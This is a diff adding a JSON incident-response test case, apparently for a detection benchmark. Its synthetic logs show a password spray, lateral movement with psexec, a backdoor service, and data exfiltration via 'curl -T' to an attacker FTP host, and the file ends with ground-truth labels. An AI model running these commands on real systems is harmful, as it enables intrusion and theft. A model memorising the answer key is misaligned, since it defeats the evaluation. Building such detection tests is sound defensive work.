@@ -1,0 +1,19 @@
+{
+  "case_id": "ir-lateral-002",
+  "description": "Attacker uses compromised domain admin to move laterally, creates backdoor service, stages data",
+  "ground_truth": ["password_spray", "vpn_success_after_spray", "lateral_movement", "persistence_service", "suspicious_archive_staged"],
+  "events": [
+    {"id": "e001", "ts": "2026-05-10T07:12:00Z", "type": "auth_fail", "source_ip": "185.220.101.47", "user": "jsmith", "host": "vpn-gateway", "detail": "bad password"},
+    {"id": "e002", "ts": "2026-05-10T07:12:08Z", "type": "auth_fail", "source_ip": "185.220.101.47", "user": "admin.baker", "host": "vpn-gateway", "detail": "bad password"},
+    {"id": "e003", "ts": "2026-05-10T07:12:15Z", "type": "auth_fail", "source_ip": "185.220.101.47", "user": "m.jones", "host": "vpn-gateway", "detail": "bad password"},
+    {"id": "e004", "ts": "2026-05-10T07:12:44Z", "type": "auth_fail", "source_ip": "185.220.101.47", "user": "svc_backup", "host": "vpn-gateway", "detail": "bad password"},
+    {"id": "e005", "ts": "2026-05-10T07:13:01Z", "type": "auth_success", "source_ip": "185.220.101.47", "user": "svc_backup", "host": "vpn-gateway", "detail": "authenticated"},
+    {"id": "e006", "ts": "2026-05-10T07:17:22Z", "type": "process", "source_ip": null, "user": "svc_backup", "host": "wks-finance-01", "detail": "net use \\\\dc01\\ipc$ /user:CORP\\administrator pass123"},
+    {"id": "e007", "ts": "2026-05-10T07:18:05Z", "type": "auth_success", "source_ip": "10.10.10.45", "user": "administrator", "host": "dc01", "detail": "lateral auth from wks-finance-01"},
+    {"id": "e008", "ts": "2026-05-10T07:19:30Z", "type": "lateral_move", "source_ip": "10.10.10.45", "user": "administrator", "host": "dc01", "detail": "psexec to file-server-02 from dc01"},
+    {"id": "e009", "ts": "2026-05-10T07:21:00Z", "type": "service_create", "source_ip": null, "user": "administrator", "host": "file-server-02", "detail": "sc create BackupSvc binpath=C:\\windows\\temp\\svc.exe start=auto"},
+    {"id": "e010", "ts": "2026-05-10T07:22:15Z", "type": "process", "source_ip": null, "user": "administrator", "host": "file-server-02", "detail": "7z.exe a -r C:\\staging\\backup_20260510.7z D:\\shares\\finance\\"},
+    {"id": "e011", "ts": "2026-05-10T07:22:18Z", "type": "file_create", "source_ip": null, "user": "administrator", "host": "file-server-02", "path": "C:\\staging\\backup_20260510.7z", "detail": "archive staged — 4.2GB"},
+    {"id": "e012", "ts": "2026-05-10T07:24:00Z", "type": "network", "source_ip": null, "user": "administrator", "host": "file-server-02", "detail": "curl -T backup_20260510.7z ftp://185.220.101.47/drop/"}
+  ]
+}
